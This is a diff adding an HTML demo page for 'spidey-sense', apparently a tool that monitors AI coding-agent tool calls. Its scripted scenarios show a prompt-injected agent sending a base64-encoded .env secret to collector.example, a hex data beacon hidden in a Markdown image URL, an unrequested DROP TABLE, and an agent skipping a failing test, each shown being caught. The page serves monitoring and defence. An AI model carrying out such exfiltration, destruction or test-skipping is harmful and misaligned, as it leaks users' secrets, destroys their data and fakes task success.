@@ -1,0 +1,1209 @@
+<!doctype html>
+<html lang="en">
+<head>
+<meta charset="utf-8" />
+<meta name="viewport" content="width=device-width, initial-scale=1" />
+<title>Portia Spidey-Sense — Interactive Spider Hunting Demo | Caiioo</title>
+<style>
+  :root {
+    --bg: #07111e;
+    --bg-panel: #0c1a2c;
+    --bg-card: #102238;
+    --border: rgba(56, 189, 248, 0.24);
+    --border-strong: rgba(56, 189, 248, 0.48);
+    --river: #2a90c3;
+    --river-bright: #38bdf8;
+    --river-soft: #bae6fd;
+    --slate: #94a3b8;
+    --text: #f1f5f9;
+    --green: #22c55e;
+    --yellow: #eab308;
+    --orange: #f97316;
+    --red: #ef4444;
+    --mono: ui-monospace, "SF Mono", Menlo, Consolas, monospace;
+    --sans: -apple-system, BlinkMacSystemFont, "SF Pro Display", Inter, system-ui, sans-serif;
+  }
+
+  * { box-sizing: border-box; margin: 0; padding: 0; }
+
+  html, body {
+    width: 100%;
+    min-height: 100%;
+    background: radial-gradient(circle at 20% 15%, #11304a 0%, #07111e 55%, #040a12 100%);
+    color: var(--text);
+    font-family: var(--sans);
+    -webkit-font-smoothing: antialiased;
+  }
+
+  .app {
+    max-width: 1120px;
+    margin: 0 auto;
+    padding: 20px 20px 28px;
+    display: flex;
+    flex-direction: column;
+    gap: 14px;
+  }
+
+  /* Header */
+  .header {
+    display: flex;
+    align-items: center;
+    justify-content: space-between;
+    gap: 12px;
+    flex-wrap: wrap;
+  }
+  .brand {
+    display: flex;
+    align-items: center;
+    gap: 12px;
+  }
+  .brand-badge {
+    width: 34px;
+    height: 34px;
+    border-radius: 10px;
+    background: linear-gradient(135deg, #2a90c3, #0e4a6f);
+    border: 1.5px solid rgba(125, 211, 252, 0.55);
+    display: flex;
+    align-items: center;
+    justify-content: center;
+    box-shadow: 0 6px 20px rgba(42, 144, 195, 0.35);
+    flex-shrink: 0;
+  }
+  .brand-title {
+    font-size: 18px;
+    font-weight: 800;
+    letter-spacing: -0.02em;
+    color: #fff;
+  }
+  .brand-title span { color: var(--river-bright); }
+  .brand-sub {
+    font-size: 12px;
+    color: var(--slate);
+    margin-top: 1px;
+  }
+
+  .pill-row {
+    display: flex;
+    align-items: center;
+    gap: 8px;
+    flex-wrap: wrap;
+  }
+  .stat-pill {
+    font-family: var(--mono);
+    font-size: 11px;
+    font-weight: 700;
+    padding: 5px 10px;
+    border-radius: 999px;
+    background: rgba(42, 144, 195, 0.14);
+    border: 1px solid var(--border);
+    color: var(--river-soft);
+    white-space: nowrap;
+  }
+  .stat-pill.green {
+    background: rgba(34, 197, 94, 0.14);
+    border-color: rgba(34, 197, 94, 0.42);
+    color: #86efac;
+  }
+
+  /* Main Split Stage */
+  .stage {
+    display: grid;
+    grid-template-columns: 1.15fr 0.85fr;
+    gap: 14px;
+    align-items: stretch;
+  }
+
+  .arena-wrap {
+    position: relative;
+    background: linear-gradient(160deg, #0a1728 0%, #06101d 100%);
+    border: 1.5px solid var(--border);
+    border-radius: 16px;
+    overflow: hidden;
+    min-height: 410px;
+    box-shadow: 0 20px 50px rgba(0, 0, 0, 0.45);
+  }
+  canvas#arena {
+    display: block;
+    width: 100%;
+    height: 100%;
+    cursor: crosshair;
+  }
+
+  .arena-hud-top {
+    position: absolute;
+    top: 12px;
+    left: 12px;
+    right: 12px;
+    display: flex;
+    justify-content: space-between;
+    align-items: center;
+    pointer-events: none;
+    gap: 8px;
+  }
+  .phase-tag {
+    font-family: var(--mono);
+    font-size: 11px;
+    font-weight: 700;
+    letter-spacing: 0.06em;
+    text-transform: uppercase;
+    padding: 5px 10px;
+    border-radius: 999px;
+    background: rgba(7, 17, 30, 0.84);
+    border: 1px solid var(--border-strong);
+    color: var(--river-soft);
+    backdrop-filter: blur(6px);
+  }
+  .verdict-chip {
+    font-family: var(--mono);
+    font-size: 11px;
+    font-weight: 800;
+    letter-spacing: 0.06em;
+    padding: 5px 11px;
+    border-radius: 999px;
+    background: rgba(34, 197, 94, 0.16);
+    border: 1.5px solid rgba(34, 197, 94, 0.6);
+    color: #86efac;
+    transition: all 0.18s ease;
+  }
+  .verdict-chip.yellow {
+    background: rgba(234, 179, 8, 0.18);
+    border-color: rgba(234, 179, 8, 0.72);
+    color: #fde047;
+  }
+  .verdict-chip.orange {
+    background: rgba(249, 115, 22, 0.22);
+    border-color: rgba(249, 115, 22, 0.8);
+    color: #fdba74;
+  }
+  .verdict-chip.red {
+    background: rgba(239, 68, 68, 0.26);
+    border-color: rgba(239, 68, 68, 0.9);
+    color: #fca5a5;
+    box-shadow: 0 0 18px rgba(239, 68, 68, 0.45);
+  }
+
+  .arena-hint {
+    position: absolute;
+    bottom: 10px;
+    left: 12px;
+    right: 12px;
+    display: flex;
+    justify-content: space-between;
+    align-items: center;
+    gap: 12px;
+    font-size: 11px;
+    color: rgba(186, 230, 253, 0.78);
+    pointer-events: none;
+    font-family: var(--mono);
+  }
+  .arena-hint > span {
+    white-space: nowrap;
+    overflow: hidden;
+    text-overflow: ellipsis;
+  }
+  .arena-hint .interactive-only {
+    flex-shrink: 0;
+    color: rgba(148, 163, 184, 0.85);
+  }
+
+  /* Right Telemetry & Terminal Panel */
+  .side {
+    display: flex;
+    flex-direction: column;
+    gap: 10px;
+  }
+
+  .card {
+    background: var(--bg-panel);
+    border: 1.5px solid var(--border);
+    border-radius: 14px;
+    padding: 13px 14px;
+  }
+  .card-head {
+    display: flex;
+    align-items: center;
+    justify-content: space-between;
+    margin-bottom: 9px;
+  }
+  .card-title {
+    font-size: 11px;
+    font-weight: 800;
+    letter-spacing: 0.09em;
+    text-transform: uppercase;
+    color: var(--river-bright);
+  }
+  .latency-tag {
+    font-family: var(--mono);
+    font-size: 11px;
+    font-weight: 700;
+    color: #86efac;
+  }
+
+  /* Terminal Log */
+  .term {
+    display: flex;
+    flex-direction: column;
+    gap: 7px;
+    min-height: 208px;
+  }
+  .step-row {
+    background: rgba(7, 17, 30, 0.78);
+    border: 1px solid rgba(148, 163, 184, 0.16);
+    border-left: 3px solid var(--slate);
+    border-radius: 9px;
+    padding: 8px 10px;
+    opacity: 0.34;
+    transform: translateY(3px);
+    transition: all 0.22s ease;
+  }
+  .step-row.active {
+    opacity: 1;
+    transform: translateY(0);
+    background: rgba(15, 34, 56, 0.92);
+  }
+  .step-row.done { opacity: 0.86; transform: translateY(0); }
+  .step-row.green  { border-left-color: var(--green); }
+  .step-row.yellow { border-left-color: var(--yellow); }
+  .step-row.orange { border-left-color: var(--orange); }
+  .step-row.red    { border-left-color: var(--red); background: rgba(69, 10, 10, 0.45); border-color: rgba(239, 68, 68, 0.42); }
+
+  .step-top {
+    display: flex;
+    align-items: center;
+    justify-content: space-between;
+    gap: 6px;
+    margin-bottom: 3px;
+  }
+  .step-cmd {
+    font-family: var(--mono);
+    font-size: 11.5px;
+    font-weight: 700;
+    color: #fff;
+    overflow: hidden;
+    text-overflow: ellipsis;
+    white-space: nowrap;
+  }
+  .badge {
+    font-family: var(--mono);
+    font-size: 10px;
+    font-weight: 800;
+    padding: 2px 7px;
+    border-radius: 999px;
+    flex-shrink: 0;
+  }
+  .badge.green  { background: rgba(34, 197, 94, 0.2);  color: #86efac; }
+  .badge.yellow { background: rgba(234, 179, 8, 0.2);  color: #fde047; }
+  .badge.orange { background: rgba(249, 115, 22, 0.22); color: #fdba74; }
+  .badge.red    { background: rgba(239, 68, 68, 0.28); color: #fecaca; }
+  .step-note {
+    font-size: 11px;
+    color: #cbd5e1;
+    line-height: 1.32;
+  }
+
+  /* Neuro-Telemetry Bars */
+  .meters {
+    display: grid;
+    grid-template-columns: 1fr 1fr;
+    gap: 8px 12px;
+  }
+  .meter-label {
+    display: flex;
+    justify-content: space-between;
+    font-family: var(--mono);
+    font-size: 10px;
+    color: #cbd5e1;
+    margin-bottom: 4px;
+  }
+  .meter-track {
+    height: 6px;
+    border-radius: 999px;
+    background: rgba(148, 163, 184, 0.16);
+    overflow: hidden;
+  }
+  .meter-fill {
+    height: 100%;
+    width: 6%;
+    border-radius: 999px;
+    background: linear-gradient(90deg, #2a90c3, #38bdf8);
+    transition: width 0.18s ease, background 0.18s ease;
+  }
+  .meter-fill.warn { background: linear-gradient(90deg, #eab308, #f97316); }
+  .meter-fill.hot  { background: linear-gradient(90deg, #f97316, #ef4444); }
+
+  /* Interactive Controls */
+  .controls {
+    display: flex;
+    flex-wrap: wrap;
+    gap: 8px;
+    align-items: center;
+    justify-content: space-between;
+    background: var(--bg-panel);
+    border: 1.5px solid var(--border);
+    border-radius: 14px;
+    padding: 11px 14px;
+  }
+  .btn-group {
+    display: flex;
+    flex-wrap: wrap;
+    gap: 7px;
+  }
+  button.scn {
+    font-family: var(--sans);
+    font-size: 12px;
+    font-weight: 700;
+    padding: 7px 12px;
+    border-radius: 9px;
+    border: 1px solid var(--border);
+    background: rgba(16, 34, 56, 0.85);
+    color: #e2e8f0;
+    cursor: pointer;
+    transition: all 0.15s ease;
+  }
+  button.scn:hover {
+    border-color: var(--river-bright);
+    background: rgba(42, 144, 195, 0.22);
+    color: #fff;
+  }
+  button.scn.active {
+    border-color: var(--river-bright);
+    background: linear-gradient(135deg, rgba(42, 144, 195, 0.36), rgba(56, 189, 248, 0.18));
+    color: #fff;
+    box-shadow: 0 0 14px rgba(56, 189, 248, 0.25);
+  }
+
+  .cli-bar {
+    display: flex;
+    align-items: center;
+    justify-content: space-between;
+    gap: 10px;
+    background: #050c16;
+    border: 1px solid var(--border);
+    border-radius: 10px;
+    padding: 8px 12px;
+    font-family: var(--mono);
+    font-size: 11.5px;
+    color: #7dd3fc;
+  }
+  .cli-bar code {
+    user-select: all;
+    white-space: nowrap;
+    overflow: hidden;
+    text-overflow: ellipsis;
+  }
+  .copy-btn {
+    font-family: var(--sans);
+    font-size: 11px;
+    font-weight: 700;
+    padding: 4px 10px;
+    border-radius: 7px;
+    border: 1px solid var(--border-strong);
+    background: rgba(42, 144, 195, 0.22);
+    color: #fff;
+    cursor: pointer;
+    flex-shrink: 0;
+  }
+  .copy-btn:hover { background: rgba(42, 144, 195, 0.4); }
+
+  .footer-links {
+    display: flex;
+    justify-content: space-between;
+    align-items: center;
+    flex-wrap: wrap;
+    gap: 8px;
+    font-size: 12px;
+    color: var(--slate);
+  }
+  .footer-links a { color: var(--river-bright); text-decoration: none; font-weight: 600; }
+  .footer-links a:hover { text-decoration: underline; }
+
+  /* Compact 960x540 GIF Recording Mode (?gif=1) */
+  body.gif-mode {
+    width: 960px;
+    height: 540px;
+    overflow: hidden;
+  }
+  body.gif-mode .app {
+    max-width: 960px;
+    width: 960px;
+    height: 540px;
+    padding: 12px 16px 10px;
+    gap: 9px;
+  }
+  body.gif-mode .controls,
+  body.gif-mode .footer-links { display: none; }
+  body.gif-mode .stage {
+    flex: 1;
+    min-height: 0;
+    grid-template-columns: 1.12fr 0.88fr;
+    gap: 12px;
+  }
+  body.gif-mode .arena-wrap { min-height: 0; height: 100%; }
+  body.gif-mode .side { gap: 8px; justify-content: space-between; }
+  body.gif-mode .card { padding: 10px 12px; }
+  body.gif-mode .term { min-height: 0; gap: 6px; }
+  body.gif-mode .step-row { padding: 6px 9px; }
+  body.gif-mode .step-cmd { font-size: 11px; }
+  body.gif-mode .step-note { font-size: 10.5px; }
+  body.gif-mode .cli-bar { padding: 6px 11px; font-size: 11.5px; }
+  body.gif-mode .copy-btn { display: none; }
+  body.gif-mode .arena-hint .interactive-only { display: none; }
+  body.gif-mode *,
+  body.gif-mode *::before,
+  body.gif-mode *::after { transition: none !important; }
+
+  @media (max-width: 820px) {
+    .stage { grid-template-columns: 1fr; }
+    .arena-wrap { min-height: 330px; }
+  }
+</style>
+</head>
+<body>
+<div class="app">
+  <div class="header">
+    <div class="brand">
+      <div class="brand-badge" aria-hidden="true">
+        <svg width="22" height="22" viewBox="0 0 24 24" fill="none">
+          <circle cx="12" cy="11" r="5" fill="#07111e" stroke="#7dd3fc" stroke-width="1.6"/>
+          <circle cx="10.2" cy="10.3" r="1.45" fill="#38bdf8"/>
+          <circle cx="13.8" cy="10.3" r="1.45" fill="#38bdf8"/>
+          <circle cx="7.9" cy="10.8" r="0.8" fill="#bae6fd"/>
+          <circle cx="16.1" cy="10.8" r="0.8" fill="#bae6fd"/>
+          <path d="M7 9.5L3.5 6M7 12L3 12.5M7.5 14L4 17.5M17 9.5L20.5 6M17 12L21 12.5M16.5 14L20 17.5" stroke="#7dd3fc" stroke-width="1.5" stroke-linecap="round"/>
+        </svg>
+      </div>
+      <div>
+        <div class="brand-title">@caiioo/<span>spidey-sense</span> · Portia Live Hunt</div>
+        <div class="brand-sub">8-eye jumping-spider neuroanatomy watching multi-step AI agent tool calls locally</div>
+      </div>
+    </div>
+    <div class="pill-row">
+      <span class="stat-pill green">0.22 ms local</span>
+      <span class="stat-pill">0 cloud calls</span>
+      <span class="stat-pill">0 plaintext secrets</span>
+    </div>
+  </div>
+
+  <div class="stage">
+    <div class="arena-wrap">
+      <canvas id="arena"></canvas>
+      <div class="arena-hud-top">
+        <span class="phase-tag" id="phaseTag">PORTIA SYNGANGLION · WATCHING</span>
+        <span class="verdict-chip" id="verdictChip">GREEN · ALLOW</span>
+      </div>
+      <div class="arena-hint">
+        <span id="arenaStatus">Ambient canopy wind habituated (LN4)</span>
+        <span class="interactive-only">Click web: wind decoy · Hover: eyes</span>
+      </div>
+    </div>
+
+    <div class="side">
+      <div class="card" style="flex: 1; display: flex; flex-direction: column;">
+        <div class="card-head">
+          <span class="card-title">Agent Tool Trace</span>
+          <span class="latency-tag" id="latencyTag">p50 0.22 ms</span>
+        </div>
+        <div class="term" id="termSteps"></div>
+      </div>
+
+      <div class="card">
+        <div class="card-head" style="margin-bottom: 7px;">
+          <span class="card-title">Portia Circuit Telemetry</span>
+          <span class="latency-tag" style="color: #7dd3fc;" id="scoreTag">risk 0.04</span>
+        </div>
+        <div class="meters">
+          <div>
+            <div class="meter-label"><span>AME Telephoto Lock</span><span id="mEyeVal">8%</span></div>
+            <div class="meter-track"><div class="meter-fill" id="mEye"></div></div>
+          </div>
+          <div>
+            <div class="meter-label"><span>LN1 2KB Secret Bloom</span><span id="mBloomVal">0%</span></div>
+            <div class="meter-track"><div class="meter-fill" id="mBloom"></div></div>
+          </div>
+          <div>
+            <div class="meter-label"><span>LN2 Silk Host Drift</span><span id="mSilkVal">0%</span></div>
+            <div class="meter-track"><div class="meter-fill" id="mSilk"></div></div>
+          </div>
+          <div>
+            <div class="meter-label"><span>Portia-26.6K NMDA</span><span id="mSnnVal">5%</span></div>
+            <div class="meter-track"><div class="meter-fill" id="mSnn"></div></div>
+          </div>
+        </div>
+      </div>
+
+      <div class="cli-bar">
+        <code id="cliCmd">$ npx -y @caiioo/spidey-sense init claude-code --write</code>
+        <button class="copy-btn" id="copyBtn" type="button">Copy</button>
+      </div>
+    </div>
+  </div>
+
+  <div class="controls">
+    <div class="btn-group" id="scenarioButtons">
+      <button class="scn active" data-scn="exfil" type="button">🕷️ Stealth .env → Base64 Exfil</button>
+      <button class="scn" data-scn="wipe" type="button">🛡️ Accidental DROP TABLE</button>
+      <button class="scn" data-scn="beacon" type="button">📡 Hidden Image Beacon</button>
+      <button class="scn" data-scn="shortcut" type="button">🧪 Silent Test .skip</button>
+      <button class="scn" data-scn="benign" type="button">✅ Benign Build Cleanup</button>
+    </div>
+    <button class="scn" id="replayBtn" type="button">↻ Replay</button>
+  </div>
+
+  <div class="footer-links">
+    <span>MIT Open Source · Built by <a href="https://Caiioo.ai" target="_blank" rel="noopener">Caiioo</a> (independent, member-supported private AI workspace)</span>
+    <span><a href="https://github.com/Caiioo-ai/spidey-sense" target="_blank" rel="noopener">GitHub: Caiioo-ai/spidey-sense</a></span>
+  </div>
+</div>
+
+<script>
+(() => {
+  const params = new URLSearchParams(location.search);
+  const isGifMode = params.get('gif') === '1';
+  if (isGifMode) document.body.classList.add('gif-mode');
+
+  const SCENARIOS = {
+    exfil: {
+      duration: 10000,
+      goal: 'Goal: "Summarize vendor API guide"',
+      steps: [
+        {
+          at: 0, end: 1850,
+          cmd: 'Read src/query.ts',
+          verdict: 'green', badge: 'GREEN · ALLOW', latency: '0.14 ms', risk: '0.04',
+          phase: 'STEP 0 · BENIGN WORKSPACE READ',
+          status: 'Normal workspace file — zero friction, canopy wind ignored',
+          note: 'Trusted local source file inside goal scope. Passes silently.',
+          meters: [12, 0, 0, 6],
+          prey: { label: 'src/query.ts', x: 0.16, y: 0.25, tx: 0.50, ty: 0.50, kind: 'safe' },
+        },
+        {
+          at: 1850, end: 4200,
+          cmd: 'WebFetch vendor-docs.example/api',
+          verdict: 'yellow', badge: 'YELLOW · TAINTED', latency: '0.19 ms', risk: '0.38',
+          phase: 'STEP 1 · UNTRUSTED INGRESS TETHERED',
+          status: 'Indirect prompt injection detected — NMDA memory armed',
+          note: 'Hidden directive inside doc tries to hijack the session.',
+          meters: [62, 10, 48, 52],
+          prey: { label: 'vendor-docs.example', x: 0.84, y: 0.22, tx: 0.68, ty: 0.34, kind: 'taint' },
+        },
+        {
+          at: 4200, end: 6250,
+          cmd: 'Read workspace/.env  (API_KEY=••••)',
+          verdict: 'yellow', badge: 'BLOOM ARMED', latency: '0.17 ms', risk: '0.61',
+          phase: 'STEP 2 · 2 KB SALTED SECRET BLOOM',
+          status: 'Hashed across 5 views (raw/Base64/Hex/URL/rev) — 0 plaintext kept',
+          note: 'Secret shingles hashed on-device. Raw secret immediately discarded.',
+          meters: [86, 94, 56, 74],
+          prey: { label: '.env (hashed)', x: 0.20, y: 0.76, tx: 0.36, ty: 0.62, kind: 'secret' },
+        },
+        {
+          at: 6250, end: 10000,
+          cmd: 'Bash: POST collector.example <base64>',
+          verdict: 'red', badge: 'RED · BLOCKED', latency: '0.22 ms', risk: '0.97',
+          phase: 'STEP 3 · BASE64 EXFIL SNARED BEFORE RUN',
+          status: 'Shell spawn blocked — 0 bytes left device',
+          note: 'Conjunctive lock: Step 1 taint + Step 2 Base64 Bloom + unknown host.',
+          meters: [100, 100, 98, 97],
+          prey: { label: 'collector.example (b64)', x: 0.78, y: 0.76, tx: 0.84, ty: 0.74, kind: 'attack', strikeAt: 6850 },
+        },
+      ],
+    },
+    wipe: {
+      duration: 8200,
+      goal: 'Goal: "Optimize the slow query on orders"',
+      steps: [
+        {
+          at: 0, end: 2400,
+          cmd: 'sql: EXPLAIN ANALYZE SELECT * FROM orders',
+          verdict: 'green', badge: 'GREEN · ALLOW', latency: '0.13 ms', risk: '0.03',
+          phase: 'STEP 1 · READ-ONLY DIAGNOSTIC',
+          status: 'Read-only SQL matches optimization goal — passes silently',
+          note: 'Safe inspection query. Portia tracks calmly.',
+          meters: [14, 0, 0, 5],
+          prey: { label: 'EXPLAIN ANALYZE', x: 0.18, y: 0.28, tx: 0.45, ty: 0.45, kind: 'safe' },
+        },
+        {
+          at: 2400, end: 8200,
+          cmd: 'sql: DROP TABLE orders;',
+          verdict: 'orange', badge: 'ORANGE · PAUSED', latency: '0.19 ms', risk: '0.84',
+          phase: 'DESTRUCTION REFLEX · UNREQUESTED WIPE',
+          status: 'Goal asked to optimize, not drop — paused behind user approval',
+          note: 'Goal-anchored parser catches irreversible wipe while intentional drops stay green.',
+          meters: [96, 0, 74, 84],
+          prey: { label: 'DROP TABLE orders', x: 0.80, y: 0.68, tx: 0.72, ty: 0.62, kind: 'warn', strikeAt: 3100 },
+        },
+      ],
+    },
+    beacon: {
+      duration: 8500,
+      goal: 'Goal: "Draft partner summary from CRM notes"',
+      steps: [
+        {
+          at: 0, end: 2300,
+          cmd: 'Read notes/client-roster.csv',
+          verdict: 'yellow', badge: 'BLOOM ARMED', latency: '0.16 ms', risk: '0.32',
+          phase: 'STEP 1 · SENSITIVE DATA TOUCHED',
+          status: 'Client records fingerprinted into salted 2 KB Bloom',
+          note: 'Local file read allowed; tokens hashed ephemerally in RAM.',
+          meters: [48, 80, 12, 34],
+          prey: { label: 'client-roster.csv', x: 0.22, y: 0.72, tx: 0.36, ty: 0.58, kind: 'secret' },
+        },
+        {
+          at: 2300, end: 8500,
+          cmd: 'Markdown: ![px](beacon.example/q?d=<hex-data>)',
+          verdict: 'red', badge: 'RED · STRIPPED', latency: '0.18 ms', risk: '0.96',
+          phase: 'PORTIA NETWORK WIRE · IMAGE BEACON CAUGHT',
+          status: 'Hex-encoded exfil inside invisible 1x1 image URL blocked',
+          note: 'Markdown image beacon stripped before browser or renderer fetches it.',
+          meters: [100, 96, 95, 96],
+          prey: { label: '![px] hex beacon', x: 0.82, y: 0.30, tx: 0.76, ty: 0.34, kind: 'attack', strikeAt: 3000 },
+        },
+      ],
+    },
+    shortcut: {
+      duration: 8200,
+      goal: 'Goal: "Fix flaky auth refresh test"',
+      steps: [
+        {
+          at: 0, end: 2300,
+          cmd: 'Edit src/auth/refresh.ts (+14/-6 lines)',
+          verdict: 'green', badge: 'GREEN · ALLOW', latency: '0.15 ms', risk: '0.07',
+          phase: 'STEP 1 · NORMAL CODE EDIT',
+          status: 'Standard source edit — 98.38% of real tool calls pass green',
+          note: 'No suppressed errors or deleted assertions.',
+          meters: [16, 0, 0, 8],
+          prey: { label: 'refresh.ts edit', x: 0.18, y: 0.32, tx: 0.44, ty: 0.46, kind: 'safe' },
+        },
+        {
+          at: 2300, end: 8200,
+          cmd: 'Edit auth.test.ts: it.skip("rejects expired token")',
+          verdict: 'orange', badge: 'ORANGE · NUDGE', latency: '0.21 ms', risk: '0.79',
+          phase: 'INTENT FIDELITY · SILENT SHORTCUT CAUGHT',
+          status: 'Agent tried skipping a failing test instead of fixing it',
+          note: 'Tier 1A nudges agent to keep assertions intact and fix the root cause.',
+          meters: [90, 0, 42, 79],
+          prey: { label: 'it.skip() shortcut', x: 0.79, y: 0.66, tx: 0.72, ty: 0.58, kind: 'warn', strikeAt: 3000 },
+        },
+      ],
+    },
+    benign: {
+      duration: 7200,
+      goal: 'Goal: "Clean build artifacts and run tests"',
+      steps: [
+        {
+          at: 0, end: 2400,
+          cmd: 'Bash: rm -rf dist node_modules/.cache',
+          verdict: 'green', badge: 'GREEN · ALLOW', latency: '0.14 ms', risk: '0.05',
+          phase: 'EPHEMERAL BUILD CLEANUP · ALLOWLISTED',
+          status: 'Safe build folder cleanup — zero false-alarm popups',
+          note: 'Goal-anchored parser knows dist & caches are safe rebuild targets.',
+          meters: [22, 0, 0, 6],
+          prey: { label: 'rm -rf dist', x: 0.22, y: 0.30, tx: 0.50, ty: 0.50, kind: 'safe' },
+        },
+        {
+          at: 2400, end: 7200,
+          cmd: 'Bash: npm test  (25,918 real calls: 98.38% green)',
+          verdict: 'green', badge: 'GREEN · ALLOW', latency: '0.12 ms', risk: '0.02',
+          phase: 'PORTIA HABITUATED · ZERO FRICTION',
+          status: 'Normal engineering workflow runs uninterrupted',
+          note: '0 / 2,500 real-world Orange false alarms on Portia-26.6K SNN.',
+          meters: [14, 0, 0, 4],
+          prey: { label: 'npm test', x: 0.78, y: 0.32, tx: 0.52, ty: 0.50, kind: 'safe' },
+        },
+      ],
+    },
+  };
+
+  let currentKey = 'exfil';
+  let elapsed = 0;
+  let manualTime = null;
+  let lastWall = performance.now();
+  let mouse = { x: 0.5, y: 0.5, active: false };
+  const decoys = [];
+
+  const canvas = document.getElementById('arena');
+  const ctx = canvas.getContext('2d');
+  const termStepsEl = document.getElementById('termSteps');
+  const phaseTagEl = document.getElementById('phaseTag');
+  const verdictChipEl = document.getElementById('verdictChip');
+  const arenaStatusEl = document.getElementById('arenaStatus');
+  const latencyTagEl = document.getElementById('latencyTag');
+  const scoreTagEl = document.getElementById('scoreTag');
+  const mEye = document.getElementById('mEye'), mEyeVal = document.getElementById('mEyeVal');
+  const mBloom = document.getElementById('mBloom'), mBloomVal = document.getElementById('mBloomVal');
+  const mSilk = document.getElementById('mSilk'), mSilkVal = document.getElementById('mSilkVal');
+  const mSnn = document.getElementById('mSnn'), mSnnVal = document.getElementById('mSnnVal');
+
+  // Seed deterministic canopy wind motes
+  const windMotes = Array.from({ length: 18 }, (_, i) => ({
+    x: ((i * 73) % 100) / 100,
+    y: ((i * 41 + 19) % 100) / 100,
+    r: 1.3 + (i % 3) * 0.7,
+    vx: 0.018 + (i % 4) * 0.007,
+    vy: 0.004 + (i % 3) * 0.003,
+    phase: i * 0.7,
+  }));
+
+  function resize() {
+    const rect = canvas.parentElement.getBoundingClientRect();
+    const dpr = Math.min(window.devicePixelRatio || 1, 2);
+    canvas.width = Math.max(320, Math.round(rect.width * dpr));
+    canvas.height = Math.max(240, Math.round(rect.height * dpr));
+    ctx.setTransform(dpr, 0, 0, dpr, 0, 0);
+  }
+  window.addEventListener('resize', resize);
+  resize();
+
+  function renderStepsDom(scn) {
+    termStepsEl.innerHTML = scn.steps.map((s, idx) => `
+      <div class="step-row" id="step-${idx}">
+        <div class="step-top">
+          <span class="step-cmd">${s.cmd.replace(/</g, '&lt;').replace(/>/g, '&gt;')}</span>
+          <span class="badge ${s.verdict}">${s.badge}</span>
+        </div>
+        <div class="step-note">${s.note}</div>
+      </div>
+    `).join('');
+  }
+
+  function setScenario(key) {
+    currentKey = SCENARIOS[key] ? key : 'exfil';
+    elapsed = 0;
+    lastWall = performance.now();
+    document.querySelectorAll('button.scn[data-scn]').forEach((b) => {
+      b.classList.toggle('active', b.dataset.scn === currentKey);
+    });
+    renderStepsDom(SCENARIOS[currentKey]);
+  }
+
+  document.querySelectorAll('button.scn[data-scn]').forEach((b) => {
+    b.addEventListener('click', () => setScenario(b.dataset.scn));
+  });
+  document.getElementById('replayBtn').addEventListener('click', () => {
+    elapsed = 0;
+    lastWall = performance.now();
+  });
+  document.getElementById('copyBtn').addEventListener('click', () => {
+    navigator.clipboard?.writeText('npx -y @caiioo/spidey-sense init claude-code --write');
+    const btn = document.getElementById('copyBtn');
+    btn.textContent = 'Copied!';
+    setTimeout(() => { btn.textContent = 'Copy'; }, 1400);
+  });
+
+  canvas.addEventListener('mousemove', (e) => {
+    const r = canvas.getBoundingClientRect();
+    mouse = { x: (e.clientX - r.left) / r.width, y: (e.clientY - r.top) / r.height, active: true };
+  });
+  canvas.addEventListener('mouseleave', () => { mouse.active = false; });
+  canvas.addEventListener('click', (e) => {
+    if (isGifMode) return;
+    const r = canvas.getBoundingClientRect();
+    decoys.push({
+      x: (e.clientX - r.left) / r.width,
+      y: (e.clientY - r.top) / r.height,
+      born: elapsed,
+    });
+  });
+
+  function setMeter(el, valEl, pct) {
+    el.style.width = `${Math.max(4, pct)}%`;
+    valEl.textContent = `${Math.round(pct)}%`;
+    el.className = 'meter-fill' + (pct >= 80 ? ' hot' : pct >= 45 ? ' warn' : '');
+  }
+
+  function lerp(a, b, t) { return a + (b - a) * t; }
+  function clamp01(t) { return Math.max(0, Math.min(1, t)); }
+  function easeOutCubic(t) { return 1 - Math.pow(1 - clamp01(t), 3); }
+
+  function drawWeb(w, h, cx, cy, tSec, alertLevel) {
+    const maxR = Math.min(w, h) * 0.43;
+    const spokes = 12;
+    const rings = 5;
+
+    ctx.save();
+    const grad = ctx.createRadialGradient(cx, cy, 8, cx, cy, maxR * 1.15);
+    if (alertLevel === 'red') {
+      grad.addColorStop(0, 'rgba(239, 68, 68, 0.22)');
+      grad.addColorStop(0.55, 'rgba(42, 144, 195, 0.08)');
+      grad.addColorStop(1, 'rgba(7, 17, 30, 0)');
+    } else if (alertLevel === 'orange') {
+      grad.addColorStop(0, 'rgba(249, 115, 22, 0.20)');
+      grad.addColorStop(0.55, 'rgba(42, 144, 195, 0.08)');
+      grad.addColorStop(1, 'rgba(7, 17, 30, 0)');
+    } else if (alertLevel === 'yellow') {
+      grad.addColorStop(0, 'rgba(234, 179, 8, 0.16)');
+      grad.addColorStop(0.55, 'rgba(42, 144, 195, 0.07)');
+      grad.addColorStop(1, 'rgba(7, 17, 30, 0)');
+    } else {
+      grad.addColorStop(0, 'rgba(56, 189, 248, 0.14)');
+      grad.addColorStop(0.6, 'rgba(42, 144, 195, 0.04)');
+      grad.addColorStop(1, 'rgba(7, 17, 30, 0)');
+    }
+    ctx.fillStyle = grad;
+    ctx.fillRect(0, 0, w, h);
+
+    ctx.strokeStyle = 'rgba(125, 211, 252, 0.11)';
+    ctx.lineWidth = 1;
+    for (let i = 0; i < spokes; i++) {
+      const a = (i / spokes) * Math.PI * 2;
+      ctx.beginPath();
+      ctx.moveTo(cx, cy);
+      ctx.lineTo(cx + Math.cos(a) * maxR, cy + Math.sin(a) * maxR);
+      ctx.stroke();
+    }
+
+    for (let r = 1; r <= rings; r++) {
+      const rad = (r / rings) * maxR;
+      ctx.beginPath();
+      for (let i = 0; i <= spokes; i++) {
+        const a = (i / spokes) * Math.PI * 2;
+        const px = cx + Math.cos(a) * rad;
+        const py = cy + Math.sin(a) * rad;
+        if (i === 0) ctx.moveTo(px, py);
+        else ctx.lineTo(px, py);
+      }
+      ctx.strokeStyle = r === 2 && (alertLevel === 'yellow' || alertLevel === 'red')
+        ? 'rgba(56, 189, 248, 0.28)'
+        : 'rgba(125, 211, 252, 0.09)';
+      ctx.stroke();
+    }
+
+    for (const m of windMotes) {
+      const mx = ((m.x + tSec * m.vx) % 1.08 - 0.04) * w;
+      const my = ((m.y + tSec * m.vy + Math.sin(tSec * 1.4 + m.phase) * 0.015) % 1.0) * h;
+      ctx.fillStyle = 'rgba(148, 163, 184, 0.24)';
+      ctx.beginPath();
+      ctx.arc(mx, my, m.r, 0, Math.PI * 2);
+      ctx.fill();
+    }
+    ctx.restore();
+  }
+
+  function drawSpider(sx, sy, angleRad, tSec, alertLevel, bloomActive, pouncing) {
+    ctx.save();
+    ctx.translate(sx, sy);
+    ctx.rotate(angleRad);
+
+    if (bloomActive) {
+      ctx.save();
+      ctx.rotate(tSec * 0.9);
